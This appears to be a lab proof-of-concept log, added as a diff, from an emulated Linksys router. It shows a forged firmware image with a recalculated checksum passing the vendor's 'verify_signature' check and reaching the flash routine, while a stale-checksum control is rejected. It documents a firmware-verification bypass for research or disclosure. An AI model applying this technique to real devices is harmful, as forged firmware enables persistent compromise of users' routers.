@@ -1,0 +1,51 @@
+B08-03 run2-gate: full-system QEMU, vendor rootfs booted with the vendor /sbin/init; guest-side
+transcript of poc.sh (virtio-serial lab.poc) merged with the vendor [fw.sh]/[up.sh] console lines.
+host probe at the same time: http-first: curl exit=0 status='HTTP/1.1 200 OK' bytes=8730 title='Linksys Smart Wi-Fi'
+
+=== LAB POC BEGIN ===
+guest: armv7l product=bronx /etc/version=1.1.10.208526 uptime=109s
+vendor lighttpd listening on :80 -> 2 socket(s); firmware-started fwupd processes: 0
+--- [1] signature-verification facilities in this production image ---
+$ ls -l /etc/fwcaps.sig /etc/keydata
+ls: /etc/fwcaps.sig: No such file or directory
+ls: /etc/keydata: No such file or directory
+$ which gpg fwkey
+[exit=1]
+$ syscfg get fwup_gpg_mode / fwup_altserver_uri
+fwup_gpg_mode='' fwup_altserver_uri=''
+--- [2] forged image (built on the host with poc/forge_linksys_img.py) ---
+$ tail -c 256 restamped.img | cut -b 1-9,33-40,41 # .LINKSYS. magic | checksum field | sign_type
+restamped.img: .LINKSYS.EEE463D20
+$ sha256sum /lab/poc/restamped.img
+c2d059c92e2837f147efa7d09f597b1e9ad0d0c11b861ed33fdf177b47bc7b91 /lab/poc/restamped.img
+$ cp restamped.img /tmp/stale.img; printf 5272FD9A > trailer checksum field # control
+stale.img: .LINKSYS.5272FD9A0 (same content, stock checksum -> must be rejected)
+--- [3] vendor gate: /usr/sbin/fwcc verify_signature (fwcc:264-270 -> verify_linksys_header) ---
+$ /usr/sbin/fwcc verify_signature /tmp/stale.img
+256 bytes (256B) copied, 0.289776 seconds, 883B/s
+59637504 bytes (56.9MB) copied, 49.821072 seconds, 1.1MB/s
+[exit=2]
+    console: [fw.sh] verify_linksys_header
+    console: [fw.sh] Checksum Error
+$ /usr/sbin/fwcc verify_signature /lab/poc/restamped.img
+256 bytes (256B) copied, 0.160163 seconds, 1.6KB/s
+59637504 bytes (56.9MB) copied, 16.055369 seconds, 3.5MB/s
+[exit=0]
+    console: [fw.sh] verify_linksys_header
+    console: [fw.sh] verify_linksys_header: success
+--- [4] web-upload flash script /usr/sbin/update (update:62 -> flash_erase/nandwrite :44,:47) ---
+$ /usr/sbin/update /lab/poc/restamped.img
+256 bytes (256B) copied, 0.026720 seconds, 9.4KB/s
+59637504 bytes (56.9MB) copied, 10.058434 seconds, 5.7MB/s
+/usr/sbin/update: line 70: BootPart: not found
+/usr/sbin/update: line 70: FirmwareImage: not found
+flash_erase: error!: /dev/
+ error 21 (Is a directory)
+/dev/: Is a directory
+[exit=1]
+    console: [up.sh] update /lab/poc/restamped.img
+    console: [fw.sh] verify_linksys_header
+    console: [fw.sh] verify_linksys_header: success
+    console: [fw.sh] Erasing kernel and rootfs partitions: ..
+    console: [fw.sh] Writing kernel and rootfs image: /lab/poc/restamped.img to ..
+[section 5 of the PoC (fwupd against a fake update server): poc_ota_transcript.txt]
